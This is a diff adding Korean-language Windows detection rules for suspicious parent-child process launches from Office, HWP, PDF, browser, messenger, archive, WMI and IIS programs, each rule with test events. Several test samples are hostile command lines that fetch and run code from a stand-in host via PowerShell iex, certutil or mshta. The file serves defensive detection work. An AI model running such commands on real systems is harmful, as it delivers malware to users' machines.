@@ -1,0 +1,471 @@
+# 문서·메일·PDF·브라우저·압축 프로그램·서버 프로그램이 명령창/스크립트를 실행하는 의심 부모-자식 관계
+area: windows-lolbin-exec
+defaults:
+  logsource: {product: windows, category: process_creation}
+  tags: [attack.execution]
+lists:
+  msoffice: &msoffice ['\WINWORD.EXE', '\EXCEL.EXE', '\POWERPNT.EXE', '\MSACCESS.EXE', '\MSPUB.EXE', '\VISIO.EXE', '\WORDPAD.EXE', '\EQNEDT32.EXE']
+  hancom: &hancom ['\Hwp.exe', '\HCell.exe', '\HShow.exe', '\HwpViewer.exe', '\Hword.exe']
+  pdf: &pdf ['\AcroRd32.exe', '\Acrobat.exe', '\FoxitPDFReader.exe', '\FoxitReader.exe', '\FoxitPhantomPDF.exe', '\PDFXEdit.exe', '\SumatraPDF.exe']
+  browsers: &browsers ['\chrome.exe', '\msedge.exe', '\firefox.exe', '\whale.exe', '\iexplore.exe', '\brave.exe', '\opera.exe']
+  archivers: &archivers ['\7zFM.exe', '\WinRAR.exe', '\Bandizip.exe', '\ALZip.exe', '\PeaZip.exe', '\7zG.exe']
+  shells: &shells ['\cmd.exe', '\powershell.exe', '\pwsh.exe']
+  scripts: &scripts ['\wscript.exe', '\cscript.exe', '\mshta.exe']
+rules:
+  # ------------------------------------------------------------------ MS Office
+  - key: lbe-office-spawns-cmd-powershell
+    title: 워드·엑셀 등 오피스 문서가 명령창/PowerShell 실행
+    description: 워드·엑셀·파워포인트 같은 오피스 프로그램이 cmd 나 powershell 을 실행했다. 악성 매크로나 문서 취약점이 실행된 대표적인 신호다.
+    level: high
+    tags: [attack.t1204.002, attack.t1059]
+    falsepositives: [매크로로 명령을 실행하는 사내 업무 문서]
+    detection:
+      sel_parent:
+        ParentImage|endswith: *msoffice
+      sel_child:
+        Image|endswith: *shells
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', CommandLine: 'powershell -enc SQBFAFgA'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\cmd.exe', ParentProcessName: 'C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE', CommandLine: 'cmd /c start mshta https://x.example.com'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', CommandLine: 'EXCEL.EXE /dde'}}
+
+  - key: lbe-office-spawns-script-host
+    title: 오피스 문서가 스크립트 실행기(wscript/cscript/mshta) 실행
+    description: 오피스 프로그램이 VBS/JS 스크립트 실행기나 mshta 를 실행했다. 악성 매크로가 추가 스크립트를 내려받아 실행하는 모습이다.
+    level: high
+    tags: [attack.t1204.002, attack.t1059.005]
+    detection:
+      sel_parent:
+        ParentImage|endswith: *msoffice
+      sel_child:
+        Image|endswith: *scripts
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\mshta.exe', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', CommandLine: 'mshta https://x.example.com/a.hta'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: 'wscript.exe \\corp.example.com\NETLOGON\map.vbs'}}
+
+  - key: lbe-office-spawns-dll-loader
+    title: 오피스 문서가 rundll32/regsvr32 로 DLL 실행
+    description: 오피스 프로그램이 rundll32 나 regsvr32 를 실행했다. 악성 매크로가 내려받은 DLL 악성코드를 실행하는 흔한 방식이다.
+    level: high
+    tags: [attack.t1204.002, attack.t1218.010, attack.t1218.011]
+    detection:
+      sel_parent:
+        ParentImage|endswith: *msoffice
+      sel_child:
+        Image|endswith: ['\rundll32.exe', '\regsvr32.exe']
+      filter_print:
+        CommandLine|contains: ['printui.dll', 'shell32.dll,Control_RunDLL', 'shell32.dll,OpenAs_RunDLL', 'ndfapi.dll', 'shwebsvc.dll']
+      condition: all of sel_* and not filter_print
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\SysWOW64\rundll32.exe', ParentImage: 'C:\Program Files (x86)\Microsoft Office\root\Office16\EXCEL.EXE', CommandLine: 'rundll32 C:\ProgramData\x.ocx,DllRegisterServer'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', CommandLine: 'rundll32.exe C:\Windows\System32\shell32.dll,OpenAs_RunDLL C:\Users\kim\Desktop\a.xyz'}}
+
+  - key: lbe-office-spawns-download-tool
+    title: 오피스 문서가 다운로드 도구(certutil/bitsadmin) 실행
+    description: 오피스 프로그램이 certutil·bitsadmin 을 실행했다. 악성 매크로가 다음 단계 악성코드를 받아 오는 모습이다.
+    level: high
+    tags: [attack.t1204.002, attack.t1105]
+    detection:
+      sel_parent:
+        ParentImage|endswith: *msoffice
+      sel_child:
+        Image|endswith: ['\certutil.exe', '\bitsadmin.exe', '\certreq.exe', '\esentutl.exe', '\expand.exe', '\extrac32.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\certutil.exe', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', CommandLine: 'certutil -urlcache -f http://x.example.com/a a'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\certutil.exe', ParentImage: 'C:\Windows\System32\cmd.exe', CommandLine: 'certutil -hashfile a.docx SHA256'}}
+
+  - key: lbe-office-spawns-proxy-lolbin
+    title: 오피스 문서가 우회 실행 도구(msbuild·installutil·cmstp 등) 실행
+    description: 오피스 프로그램이 msbuild·installutil·regasm·cmstp·forfiles·msiexec·wmic 같은 대리 실행 도구를 실행했다. 악성 매크로가 탐지를 피해 코드를 실행하려는 시도다.
+    level: high
+    tags: [attack.t1204.002, attack.t1218]
+    detection:
+      sel_parent:
+        ParentImage|endswith: *msoffice
+      sel_child:
+        Image|endswith: ['\msbuild.exe', '\installutil.exe', '\regasm.exe', '\regsvcs.exe', '\cmstp.exe', '\forfiles.exe', '\pcalua.exe', '\hh.exe', '\odbcconf.exe', '\msiexec.exe', '\wmic.exe', '\msdt.exe', '\control.exe', '\scriptrunner.exe', '\schtasks.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\msdt.exe', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', CommandLine: 'msdt.exe ms-msdt:/id PCWDiagnostic /skip force'}}
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Microsoft.NET\Framework\v4.0.30319\MSBuild.exe', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE', CommandLine: 'MSBuild.exe C:\ProgramData\a.xml'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\Microsoft Office\root\Office16\MSOSYNC.EXE', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', CommandLine: 'MSOSYNC.EXE'}}
+
+  - key: lbe-office-spawns-user-path-exe
+    title: 오피스 문서가 임시·공용 폴더의 실행 파일 실행
+    description: 오피스 프로그램이 Temp·AppData·Public·ProgramData 에 있는 실행 파일을 바로 실행했다. 매크로가 떨어뜨린 악성 파일을 실행하는 모습이다.
+    level: high
+    tags: [attack.t1204.002]
+    detection:
+      sel_parent:
+        ParentImage|endswith: *msoffice
+      sel_child:
+        Image|contains: ['\AppData\Local\Temp\', '\AppData\Roaming\', '\Users\Public\', '\ProgramData\', '\Windows\Temp\', '\Downloads\']
+      filter_office:
+        Image|contains: ['\Microsoft\Office\', '\Microsoft Office\', '\Microsoft\OneDrive\', '\Microsoft\Teams\']
+      condition: all of sel_* and not filter_office
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\kim\AppData\Roaming\svchost.exe', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', CommandLine: 'C:\Users\kim\AppData\Roaming\svchost.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\kim\AppData\Local\Microsoft\OneDrive\OneDrive.exe', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', CommandLine: 'OneDrive.exe /sharing'}}
+
+  - key: lbe-onenote-spawns-script-or-shell
+    title: OneNote 가 스크립트·명령창 실행
+    description: OneNote 가 cmd·powershell·wscript·mshta·rundll32 등을 실행했다. OneNote 파일에 악성 스크립트를 첨부해 클릭을 유도하는 피싱이 자주 발견된다.
+    level: high
+    tags: [attack.t1204.002]
+    detection:
+      sel_parent:
+        ParentImage|endswith: ['\ONENOTE.EXE', '\onenoteim.exe']
+      sel_child:
+        Image|endswith: ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe', '\regsvr32.exe', '\hh.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\ONENOTE.EXE', CommandLine: 'wscript.exe C:\Users\kim\AppData\Local\Temp\OneNote\16.0\Exported\{1}\NT\0\click.wsf'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\Microsoft Office\root\Office16\ONENOTEM.EXE', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\ONENOTE.EXE', CommandLine: 'ONENOTEM.EXE /tsr'}}
+
+  - key: lbe-outlook-spawns-script-or-shell
+    title: Outlook 메일 프로그램이 스크립트·명령창 실행
+    description: Outlook 이 cmd·powershell·wscript·mshta 등을 직접 실행했다. 메일 첨부 파일의 악성 스크립트를 열었거나 메일 규칙이 악용된 경우다.
+    level: high
+    tags: [attack.t1204.002, attack.t1566.001]
+    detection:
+      sel_parent:
+        ParentImage|endswith: '\OUTLOOK.EXE'
+      sel_child:
+        Image|endswith: ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe', '\regsvr32.exe', '\hh.exe', '\certutil.exe', '\bitsadmin.exe']
+      filter_open:
+        CommandLine|contains: ['shell32.dll,OpenAs_RunDLL', 'shell32.dll,Control_RunDLL']
+      condition: all of sel_* and not filter_open
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE', CommandLine: 'wscript.exe "C:\Users\kim\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\AB12CD\invoice.js"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE', CommandLine: 'WINWORD.EXE /n "C:\Users\kim\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\AB12CD\report.docx"'}}
+
+  - key: lbe-outlook-runs-attachment-exe
+    title: Outlook 첨부 파일 임시 폴더에서 실행 파일 실행
+    description: Outlook 첨부 파일이 저장되는 임시 폴더(Content.Outlook)의 실행 파일이 실행됐다. 메일로 받은 악성 프로그램을 사용자가 바로 연 것이다.
+    level: high
+    tags: [attack.t1204.002, attack.t1566.001]
+    detection:
+      sel_path:
+        Image|contains: '\Content.Outlook\'
+      sel_ext:
+        Image|endswith: ['.exe', '.scr', '.com', '.pif', '.cpl']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\kim\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\Q1W2E3\견적서.scr', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE', CommandLine: '견적서.scr /S'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE', CommandLine: 'WINWORD.EXE "C:\Users\kim\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\Q1W2E3\a.docx"'}}
+
+  # ------------------------------------------------------------------ 한컴오피스 (국내 환경)
+  - key: lbe-hancom-spawns-shell
+    title: 한글(HWP) 등 한컴오피스 문서가 명령창/PowerShell 실행
+    description: 한글·한셀·한쇼 프로그램이 cmd 나 powershell 을 실행했다. 국내를 노린 악성 HWP 문서 공격에서 자주 보이는 모습이다.
+    level: high
+    tags: [attack.t1204.002, attack.t1059]
+    detection:
+      sel_parent:
+        ParentImage|endswith: *hancom
+      sel_child:
+        Image|endswith: *shells
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Program Files (x86)\HNC\Office 2020\HOffice110\Bin\Hwp.exe', CommandLine: 'cmd /c C:\Users\Public\a.bat'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentProcessName: 'C:\Program Files (x86)\Hnc\Office 2022\HOffice120\Bin\Hwp.exe', CommandLine: 'powershell -w hidden'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\HNC\Office 2020\HOffice110\Bin\HncUpdate.exe', ParentImage: 'C:\Program Files (x86)\HNC\Office 2020\HOffice110\Bin\Hwp.exe', CommandLine: 'HncUpdate.exe /check'}}
+
+  - key: lbe-hancom-spawns-script-lolbin
+    title: 한컴오피스 문서가 스크립트·DLL 실행 도구 실행
+    description: 한글·한셀·한쇼가 wscript·cscript·mshta·rundll32·regsvr32 를 실행했다. HWP 문서 안의 개체나 스크립트로 악성코드를 실행하는 국내 표적 공격 수법이다.
+    level: high
+    tags: [attack.t1204.002, attack.t1218]
+    detection:
+      sel_parent:
+        ParentImage|endswith: *hancom
+      sel_child:
+        Image|endswith: ['\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe', '\regsvr32.exe', '\certutil.exe', '\bitsadmin.exe', '\curl.exe', '\msiexec.exe', '\schtasks.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', ParentImage: 'C:\Program Files (x86)\HNC\Office 2020\HOffice110\Bin\Hwp.exe', CommandLine: 'wscript.exe C:\Users\kim\AppData\Local\Temp\Hnc\x.vbs'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: 'wscript.exe C:\Users\kim\AppData\Local\Temp\Hnc\x.vbs'}}
+
+  - key: lbe-hancom-spawns-temp-exe
+    title: 한컴오피스 문서가 임시·사용자 폴더의 실행 파일 실행
+    description: 한글 등 한컴오피스 프로그램이 Temp·AppData·Public 의 실행 파일을 실행했다. 문서에 숨겨진 악성 파일이 풀려 실행된 것일 가능성이 높다.
+    level: high
+    tags: [attack.t1204.002]
+    detection:
+      sel_parent:
+        ParentImage|endswith: *hancom
+      sel_child:
+        Image|contains: ['\AppData\Local\Temp\', '\AppData\Roaming\', '\Users\Public\', '\ProgramData\', '\Windows\Temp\']
+      filter_hnc:
+        Image|contains: ['\HNC\', '\Hnc\', '\Hancom']
+      condition: all of sel_* and not filter_hnc
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\kim\AppData\Local\Temp\update.exe', ParentImage: 'C:\Program Files (x86)\HNC\Office 2020\HOffice110\Bin\Hwp.exe', CommandLine: 'C:\Users\kim\AppData\Local\Temp\update.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\ProgramData\Hnc\Update\HncUpdateHelper.exe', ParentImage: 'C:\Program Files (x86)\HNC\Office 2020\HOffice110\Bin\Hwp.exe', CommandLine: 'HncUpdateHelper.exe'}}
+
+  - key: lbe-hancom-ghostscript-spawns-shell
+    title: 한컴오피스 EPS 처리기(gbb.exe)가 명령창·스크립트 실행
+    description: 한글 문서의 EPS 그림을 처리하는 고스트스크립트(gbb.exe)가 cmd·powershell·스크립트를 실행했다. 악성 EPS 개체를 이용한 HWP 취약점 공격의 전형적인 흔적이다.
+    level: critical
+    tags: [attack.t1203]
+    detection:
+      sel_parent:
+        ParentImage|endswith: ['\gbb.exe', '\gswin32c.exe', '\gswin64c.exe']
+      sel_child:
+        Image|endswith: ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe', '\regsvr32.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Program Files (x86)\Hnc\Office 2018\HOffice100\Bin\ImgFilter\gbb.exe', CommandLine: 'cmd /c C:\Users\Public\a.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\conhost.exe', ParentImage: 'C:\Program Files (x86)\Hnc\Office 2018\HOffice100\Bin\ImgFilter\gbb.exe', CommandLine: '\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1'}}
+
+  # ------------------------------------------------------------------ PDF / 브라우저 / 메신저 / 압축
+  - key: lbe-pdf-reader-spawns-shell-script
+    title: PDF 뷰어가 명령창·스크립트 실행
+    description: Acrobat·Foxit 같은 PDF 뷰어가 cmd·powershell·wscript·mshta 를 실행했다. 악성 PDF 의 취약점이나 내장 실행 기능이 악용된 신호다.
+    level: high
+    tags: [attack.t1204.002, attack.t1203]
+    detection:
+      sel_parent:
+        ParentImage|endswith: *pdf
+      sel_child:
+        Image|endswith: ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe', '\regsvr32.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Program Files (x86)\Adobe\Acrobat Reader DC\Reader\AcroRd32.exe', CommandLine: 'cmd.exe /c start C:\Users\Public\a.vbs'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\Adobe\Acrobat Reader DC\Reader\AcroCEF\RdrCEF.exe', ParentImage: 'C:\Program Files (x86)\Adobe\Acrobat Reader DC\Reader\AcroRd32.exe', CommandLine: 'RdrCEF.exe --type=renderer'}}
+
+  - key: lbe-browser-spawns-script-host
+    title: 웹 브라우저가 스크립트 실행기(wscript/cscript/mshta) 실행
+    description: 크롬·엣지·웨일·파이어폭스가 wscript·cscript·mshta 를 실행했다. 웹에서 받은 악성 .js·.vbs·.hta 파일을 사용자가 다운로드 창에서 바로 연 경우다.
+    level: high
+    tags: [attack.t1204.002, attack.t1189]
+    detection:
+      sel_parent:
+        ParentImage|endswith: *browsers
+      sel_child:
+        Image|endswith: *scripts
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', ParentImage: 'C:\Program Files\Google\Chrome\Application\chrome.exe', CommandLine: '"C:\Windows\System32\WScript.exe" "C:\Users\kim\Downloads\Update.js"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\Google\Chrome\Application\chrome.exe', ParentImage: 'C:\Program Files\Google\Chrome\Application\chrome.exe', CommandLine: 'chrome.exe --type=renderer'}}
+
+  - key: lbe-browser-spawns-shell
+    title: 웹 브라우저가 명령창/PowerShell 실행
+    description: 웹 브라우저가 cmd 나 powershell 을 실행했다. 브라우저 취약점 공격이나 가짜 '수정하기' 안내(복사-붙여넣기 유도) 등 웹 기반 공격의 신호일 수 있다. 확장 프로그램 연동(native messaging)은 제외한다.
+    level: medium
+    tags: [attack.t1189, attack.t1059]
+    falsepositives: [브라우저와 연동되는 일부 보안·인증 프로그램]
+    detection:
+      sel_parent:
+        ParentImage|endswith: *browsers
+      sel_child:
+        Image|endswith: *shells
+      filter_native:
+        CommandLine|contains: ['chrome-extension://', 'moz-extension://', '--parent-window=', 'chrome-native-messaging']
+      condition: all of sel_* and not filter_native
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe', CommandLine: 'powershell -c iex(iwr https://x.example.com)'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Program Files\Google\Chrome\Application\chrome.exe', CommandLine: 'C:\Windows\system32\cmd.exe /d /c "C:\Program Files\Vendor\host.exe" chrome-extension://abcdefghijklmnop/ --parent-window=0 < \\.\pipe\chrome.nativeMessaging.in.1 > \\.\pipe\chrome.nativeMessaging.out.1'}}
+
+  - key: lbe-messenger-spawns-script
+    title: 메신저(카카오톡 등)에서 받은 스크립트 바로 실행
+    description: 카카오톡·텔레그램·디스코드 같은 메신저가 wscript·cscript·mshta·cmd 를 실행했다. 메신저로 받은 악성 스크립트 파일을 사용자가 바로 연 경우다.
+    level: high
+    tags: [attack.t1204.002, attack.t1566.003]
+    detection:
+      sel_parent:
+        ParentImage|endswith: ['\KakaoTalk.exe', '\Telegram.exe', '\Discord.exe', '\LINE.exe', '\Slack.exe', '\Teams.exe', '\ms-teams.exe']
+      sel_child:
+        Image|endswith: ['\wscript.exe', '\cscript.exe', '\mshta.exe', '\cmd.exe', '\powershell.exe', '\rundll32.exe', '\regsvr32.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', ParentImage: 'C:\Program Files (x86)\Kakao\KakaoTalk\KakaoTalk.exe', CommandLine: 'wscript.exe "C:\Users\kim\Documents\카카오톡 받은 파일\청첩장.vbs"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\Kakao\KakaoTalk\KakaoTalk.exe', ParentImage: 'C:\Windows\explorer.exe', CommandLine: 'KakaoTalk.exe'}}
+
+  - key: lbe-archiver-spawns-script
+    title: 압축 프로그램 안에서 스크립트·바로가기 바로 실행
+    description: 반디집·알집·7-Zip·WinRAR 창에서 파일을 더블클릭해 wscript·cscript·mshta·cmd 가 실행됐다. 압축 파일 속 악성 스크립트를 여는 피싱 수법이다.
+    level: high
+    tags: [attack.t1204.002]
+    detection:
+      sel_parent:
+        ParentImage|endswith: *archivers
+      sel_child:
+        Image|endswith: ['\wscript.exe', '\cscript.exe', '\mshta.exe', '\cmd.exe', '\powershell.exe', '\rundll32.exe', '\regsvr32.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', ParentImage: 'C:\Program Files\Bandizip\Bandizip.exe', CommandLine: 'wscript.exe "C:\Users\kim\AppData\Local\Temp\Bandizip\a\인보이스.js"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE', ParentImage: 'C:\Program Files\Bandizip\Bandizip.exe', CommandLine: 'EXCEL.EXE "C:\Users\kim\AppData\Local\Temp\Bandizip\a\매출.xlsx"'}}
+
+  # ------------------------------------------------------------------ 스크립트 실행기 / WMI
+  - key: lbe-script-host-spawns-lolbin
+    title: VBS/JS 스크립트가 DLL·설치 우회 도구 실행
+    description: wscript·cscript 가 rundll32·regsvr32·mshta·msiexec·certutil·bitsadmin 등을 실행했다. 악성 스크립트가 다음 단계 악성코드를 받아 실행하는 흔한 흐름이다.
+    level: high
+    tags: [attack.t1059.005, attack.t1059.007, attack.t1218]
+    detection:
+      sel_parent:
+        ParentImage|endswith: ['\wscript.exe', '\cscript.exe']
+      sel_child:
+        Image|endswith: ['\rundll32.exe', '\regsvr32.exe', '\mshta.exe', '\certutil.exe', '\bitsadmin.exe', '\curl.exe', '\hh.exe', '\installutil.exe', '\regasm.exe', '\regsvcs.exe', '\odbcconf.exe', '\forfiles.exe', '\pcalua.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\rundll32.exe', ParentImage: 'C:\Windows\System32\wscript.exe', CommandLine: 'rundll32 C:\Users\kim\AppData\Local\Temp\a.dll,Start'}}
+        - win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\certutil.exe', ParentProcessName: 'C:\Windows\System32\cscript.exe', CommandLine: 'certutil -urlcache -f http://x.example.com/a a'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\net.exe', ParentImage: 'C:\Windows\System32\wscript.exe', CommandLine: 'net use Z: \\fs01\share'}}
+
+  - key: lbe-script-host-spawns-powershell
+    title: VBS/JS 스크립트가 PowerShell 실행
+    description: wscript·cscript 가 PowerShell 을 실행했다. 악성 첨부 스크립트가 PowerShell 로 다음 단계를 실행하는 흔한 흐름이다.
+    level: medium
+    tags: [attack.t1059.005, attack.t1059.001]
+    falsepositives: [PowerShell 을 호출하는 사내 로그온·관리 스크립트]
+    detection:
+      sel_parent:
+        ParentImage|endswith: ['\wscript.exe', '\cscript.exe']
+      sel_child:
+        Image|endswith: ['\powershell.exe', '\pwsh.exe']
+      filter_logon:
+        ParentCommandLine|contains: ['\NETLOGON\', '\SYSVOL\']
+      condition: all of sel_* and not filter_logon
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\wscript.exe', ParentCommandLine: 'wscript.exe C:\Users\kim\Downloads\doc.js', CommandLine: 'powershell -nop -w hidden -c ...'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\wscript.exe', ParentCommandLine: 'wscript.exe \\corp.example.com\NETLOGON\logon.vbs', CommandLine: 'powershell -File \\corp.example.com\NETLOGON\drives.ps1'}}
+
+  - key: lbe-wmiprvse-spawns-shell-script
+    title: WMI 서비스(WmiPrvSE)가 명령창·스크립트 실행
+    description: WMI 공급자 호스트가 cmd·powershell·스크립트 실행기를 실행했다. WMI 로 원격·로컬 명령을 실행하는 공격(예 wmic process call create)의 결과로 나타난다.
+    level: medium
+    tags: [attack.t1047]
+    falsepositives: [WMI 로 명령을 실행하는 자산 관리·배포 도구]
+    detection:
+      sel_parent:
+        ParentImage|endswith: '\WmiPrvSE.exe'
+      sel_child:
+        Image|endswith: ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe', '\regsvr32.exe']
+      filter_ccm:
+        CommandLine|contains: ['\CCM\', 'ccmexec', '\Microsoft Intune', '\IntuneManagementExtension\']
+      condition: all of sel_* and not filter_ccm
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe', CommandLine: 'cmd.exe /Q /c cd \ 1> \\127.0.0.1\ADMIN$\__1700000000 2>&1'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe', CommandLine: 'powershell -File C:\Windows\CCM\SystemTemp\detect.ps1'}}
+
+  # ------------------------------------------------------------------ 서버 프로그램 (웹셸 / DB)
+  - key: lbe-iis-spawns-shell
+    title: IIS 웹 서버(w3wp)가 명령창·PowerShell 실행
+    description: IIS 웹 서버 작업 프로세스가 cmd·powershell 을 실행했다. 웹 서버에 심어진 웹셸로 공격자가 명령을 내리는 전형적인 모습이다.
+    level: high
+    tags: [attack.t1505.003, attack.t1059]
+    detection:
+      sel_parent:
+        ParentImage|endswith: '\w3wp.exe'
+      sel_child:
+        Image|endswith: ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe', '\certutil.exe', '\whoami.exe', '\net.exe', '\net1.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', ParentImage: 'C:\Windows\System32\inetsrv\w3wp.exe', CommandLine: 'cmd.exe /c whoami'}}
+      nomatch:
